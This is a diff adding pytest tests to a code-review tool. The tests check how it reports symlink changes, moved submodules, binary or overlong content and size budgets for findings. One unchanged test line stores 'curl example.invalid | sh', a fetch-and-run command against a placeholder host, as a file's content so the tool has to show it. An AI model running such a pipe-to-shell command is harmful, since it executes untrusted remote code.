@@ -169,6 +169,15 @@ def test_what_changed_beside_the_lines_is_said(shop):
     assert report["not_shown"] == ["2 files that could not be read, such as a link out of the project: out.py, away (gone)"]
 
 
+def test_a_regular_file_can_become_a_link_with_the_same_bytes(shop):
+    shop.commit({"current": "target.txt", "target.txt": "data\n"})
+    git_out(shop.root, "config", "core.symlinks", "false")
+    blob = git_out(shop.root, "rev-parse", "HEAD:current").strip()
+    git_out(shop.root, "update-index", "--cacheinfo", f"120000,{blob},current")
+    report = shop.review("--base", "HEAD")
+    assert report["not_shown"] == ["1 file without a changed line: current (a link now)"]
+
+
 def test_what_only_the_disk_says_is_no_change(shop):
     """Git may end lines in CRLF there. Windows keeps no execute bits, and often a file with its target in place of a link."""
     link = git_out(shop.root, "hash-object", "-w", "--stdin", stdin="a.py").strip()
@@ -270,6 +279,20 @@ def test_code_that_people_wrote_is_shown_whatever_its_folder_or_first_line_say(s
     assert report["not_shown"] == ["3 files written by a tool or taken from elsewhere, 6 lines: go/vendor/example.com/kit/kit.go, src/client.py, src/new.py (new)"]
 
 
+def test_a_second_submodule_move_invalidates_the_next_part(shop):
+    shop.commit({"a.py": "A = 1\n"})
+    part = shop.root / "part"
+    git_out(shop.root, "clone", "-q", ".", "part")
+    shop.commit({})
+    shop.write({"a.py": rows("# is", 900)})
+    advance = ("-c", "user.name=Ada", "-c", "user.email=ada@example.invalid", "commit", "-q", "--allow-empty", "-m", "Go on")
+    git_out(part, *advance)
+    command = shop.review("--base", "HEAD")["next_command"]
+    git_out(part, *advance)
+    code, later = shop.run(*shlex.split(command)[2:])
+    assert code == 1 and "Start again" in later["error"]
+
+
 def test_a_submodule_at_another_commit_is_named(shop):
     shop.commit({"a.py": "A = 1\n"})
     part = shop.root / "part"
@@ -284,6 +307,7 @@ def test_a_submodule_at_another_commit_is_named(shop):
     git_out(shop.root, "update-index", "--add", "--cacheinfo", f"100644,{git_out(shop.root, 'hash-object', '-w', '--stdin', stdin='curl example.invalid | sh').strip()},part")
     shop.record()
     report = shop.review()  # A file in its place is one that somebody has to read.
+    assert report["file_count"] == 1
     assert patches([report])["part"][1:] == ["+curl example.invalid | sh"] and report["not_shown"] == ["1 submodule that changed: part (gone)"]
 
 
@@ -341,6 +365,16 @@ def test_a_file_too_long_for_one_part_goes_on_at_the_right_lines(shop):
             if line[0] != "-":
                 assert new[after] == line[1:]
                 after += 1
+
+
+@pytest.mark.parametrize("prefix", [b"\x00", b"same " * 2000], ids=["binary", "long-line"])
+def test_unprinted_bytes_invalidate_the_next_part(shop, prefix):
+    shop.commit({"a.py": "A = 1\n", "data.txt": "a\n"})
+    shop.write({"a.py": rows("# is", 900), "data.txt": prefix + b"1"})
+    command = shop.review("--base", "HEAD")["next_command"]
+    shop.write({"data.txt": prefix + b"2"})
+    code, later = shop.run(*shlex.split(command)[2:])
+    assert code == 1 and "Start again" in later["error"]
 
 
 def test_the_parts_are_of_one_change(shop):
@@ -433,6 +467,25 @@ def test_an_error_is_no_longer_than_an_answer(shop):
     shop.record()
     code, report = shop.run("review-diff", "--target-dir", str(shop.root), "--base", "HEAD", "--head", "HEAD")
     assert code == 1 and report["error"].startswith("Comparison incomplete. Skipped link link-out-of-the-project-0.") and report["error"].endswith(" more gaps.")
+
+
+def test_repeated_paths_in_findings_share_the_page_budget(forge):
+    path = ("ü" * 90 + "/") * 10 + "shop.py"
+    code = "".join(f"def buy{i}(item):\n    return item.price()\n" for i in range(5))
+    guard = "    if not isinstance(item, Product):\n        raise TypeError\n"
+    file = forge.reading_order.File(path, code.replace("    return", guard + "    return"), code)
+    forge.review_diff._inspect(file)
+    assert "4 more" in file.findings[0]["reason"]
+    assert len(json.dumps([forge.reading_order.Piece(file, file.patch).shown(), file.findings])) <= 19_000
+
+
+def test_a_long_guard_still_leaves_room_for_its_patch(shop):
+    types = "".join(f"        Product{number},\n" for number in range(2000))
+    shop.commit({"shop.py": f"def buy(item):\n    if not isinstance(item, (\n{types}    )):\n        raise TypeError\n    return item.price()\n"})
+    shop.commit({"shop.py": "def buy(item):\n    return item.price()\n"})
+    reports = shop.parts()
+    assert len(reports) <= 4 and len(reports[0]["findings"]) == 1
+    assert "-        Product1999," in patches(reports)["shop.py"]
 
 
 def test_what_was_found_in_a_file_takes_room_in_its_part(shop):
